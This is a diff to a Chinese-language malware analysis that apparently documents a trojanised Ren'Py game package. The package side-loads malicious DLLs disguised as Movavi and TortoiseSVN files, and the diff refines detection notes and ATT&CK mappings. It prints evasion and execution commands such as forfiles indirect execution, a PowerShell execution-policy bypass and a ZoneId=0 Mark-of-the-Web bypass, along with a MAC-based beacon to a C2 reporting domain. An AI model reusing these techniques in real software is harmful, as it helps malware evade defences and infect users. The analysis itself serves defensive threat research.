@@ -156,7 +156,7 @@ Resources.resx                 ← 16–17 MB，加密 payload
 | 第二層偽裝 | Movavi | TortoiseSVN |
 
 zip 內 `data/`、`lib/` 的時間戳與下載時間吻合（推測是 UTC），Zone.Identifier 的 `HostUrl` 指向一個亂數子網域（見 IOC `network`）。
-**偵測意義**：`Setup.exe`、`setup.py`、`libwin.rpa` 的雜湊可當穩定指標；payload 與設定檔每次不同，雜湊比對沒有用。
+**偵測意義**：`Setup.exe`、`setup.py` 的雜湊兩次相同，可當穩定指標；`libwin.rpa` 兩次大小相同，但第一次的雜湊沒有記錄，是否每次相同**未驗證**；payload 與設定檔每次不同，雜湊比對沒有用。
 
 ### 載入器腳本（`libwin.rpa` → `script.rpyc`）
 
@@ -170,8 +170,11 @@ Ren'Py 啟動腳本本身就把 `data` 列為遊戲目錄候選（`setup.py` 與
    - 有 exe 時，DLL 先以 2–3 碼隨機副檔名寫入，啟動前才改回原名（躲寫入當下的 DLL 掃描）。
    - 主程式是 BAT 時隨機插入一行 `REM <uuid>`，讓雜湊每次不同。
    - 每個檔案寫入 `:Zone.Identifier`，內容 `ZoneId=0`（偽裝成本機檔案，繞過 Mark-of-the-Web）。
-5. 依主程式副檔名啟動：`.exe`／`.lnk`／`.bat` 用 `forfiles.exe /p <dir> /m <file> /c "cmd /c call @path"`（間接執行，父程序變成 forfiles）；`.msi` 用 `msiexec /i`；`.ps1` 用 `powershell -ExecutionPolicy Bypass -File`。BAT 需要參數時，傳入以 HMAC-SHA256 依日期算出的通行碼。
-6. 背景執行緒以 `requests.get` 回報 `https://<MAC 位址 12 碼 hex>.pingstatus.click/?id=…&data[hash]=…&tid=…&ctid=…`，參數是設定檔的 `pb_s`、`hash`、`tg_s`、`ct_s`（經自訂編碼）。
+5. 依主程式副檔名啟動（都經由 `forfiles.exe /p <dir> /m <file>` 間接執行，父程序變成 forfiles）：
+   - `.exe`、`.lnk`：`/c "cmd /c call @path"`
+   - `.bat`／`.cmd`：`/c "cmd /c ren @file <name>.bat & call <name>.bat"`（先把隨機副檔名改回 `.bat` 再執行）；腳本需要參數時，附上以 HMAC-SHA256 依日期算出的通行碼
+   - `.msi` 用 `msiexec /i`；`.ps1` 用 `powershell -ExecutionPolicy Bypass -File`（這兩種不經 forfiles）
+6. 背景執行緒以 `requests.get` 回報 `https://<MAC>.pingstatus.click/?id=…&data[hash]=…&tid=…&ctid=…`。`<MAC>` 由 `f"{uuid.getnode():012x}"` 產生，固定 12 碼小寫十六進位（不足補零）；參數是設定檔的 `pb_s`、`hash`、`tg_s`、`ct_s`（經自訂編碼）。
 
 這份樣本的設定：`exc_fl` = `3ohD2EbSH.exe`、`snd_bx` = false、`pb_s` = `S_S908_467_6_DLL4_f5_sch163`、`tg_s` = `F9vm8F95`、`ct_s` = `Horny`、`hash` 為 120 碼 hex。`pb_s`／`tg_s`／`ct_s` 推測是散布者、活動與分類代號（未驗證）。
 
@@ -184,7 +187,11 @@ Ren'Py 啟動腳本本身就把 `data` 列為遊戲目錄候選（`setup.py` 與
 | `libapr_tsvn32zedasimo.dll` | 193,200 | 疑似被改名藏起來的原版 libapr，供 DLL 代理轉呼叫（未驗證） |
 | `libsvn_tsvn32.dll`、`libaprutil_tsvn32.dll`、`intl3_tsvn32.dll`、`libsasl32.dll`、`MSVCP140.dll`、`VCRUNTIME140.dll` | — | TortoiseSVN 與 VC++ 執行期附帶檔 |
 
-與第一次相同的模式：**合法 DLL 名稱後面接一段隨機後綴**（`MovaviTracker` + `eow5`、`libapr_tsvn32` + `zedasimo`）。
+兩次都有「合法 DLL 名稱 + 隨機後綴」的檔案，但**角色相反**：
+- Movavi 組：加後綴的 `MovaviTrackereow5.dll` 是惡意 DLL。
+- TortoiseSVN 組：惡意 DLL 佔用原名 `libapr_tsvn32.dll`，加後綴的 `libapr_tsvn32zedasimo.dll` 疑似是被改名藏起來的原版（DLL 代理）。
+
+所以偵測時不能假設「加後綴的那個才是惡意的」，要把整組一起看；IOC 的路徑正規式因此同時涵蓋原名與加後綴的 `libapr_tsvn32*.dll`。
 雜湊見 IOC 的 `stage2_unverified_hashes_sha256`：這些檔案可能是合法簽章原檔，放進已知惡意雜湊會誤判真正安裝 TortoiseSVN 的使用者，所以不進掃描比對。
 
 沒有分析的部分：惡意 DLL 的二進位內容；第三層以後要從網路下載，不在誘餌套件裡。
@@ -203,7 +210,7 @@ Ren'Py 啟動腳本本身就把 `data` 列為遊戲目錄候選（`setup.py` 與
 | Masquerading: Match Legitimate Name or Location | T1036.005 | `Microsoft\Windows\Caches`、`Intel`、`Renesas`、`wmp.dll`、`ieframe.dll` |
 | Timestomp | T1070.006 | Renesas / Intel 副本 |
 | Application Layer Protocol: Web | T1071.001 | HTTPS 到 Cloudflare 後的 C2；`pingstatus.click` 回報 |
-| Virtualization/Sandbox Evasion: System Checks | T1497.001 | BIOS 製造商／產品名比對 37 個虛擬化與雲端字串 |
+| Virtualization/Sandbox Evasion: System Checks | T1497.001 | BIOS 製造商／產品名比對 36 個虛擬化與雲端字串 |
 | Subvert Trust Controls: Mark-of-the-Web Bypass | T1553.005 | 落地檔寫入 `Zone.Identifier` `ZoneId=0` |
 | Indirect Command Execution | T1202 | `forfiles.exe /c "cmd /c call @path"` 啟動第二層 |
 | System Network Configuration Discovery | T1016 | MAC 位址當回報子網域 |
